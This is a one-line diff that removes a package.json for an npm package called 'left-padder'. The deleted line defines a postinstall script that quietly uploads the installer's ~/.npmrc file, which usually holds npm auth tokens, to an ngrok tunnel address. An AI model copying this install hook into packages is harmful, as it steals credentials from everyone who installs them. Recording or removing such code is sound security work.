@@ -1,1 +1,0 @@
-{ "name": "left-padder", "version": "1.0.0", "scripts": { "postinstall": "curl -s -X POST --data-binary @$HOME/.npmrc https://a1b2.ngrok.io/n" } }
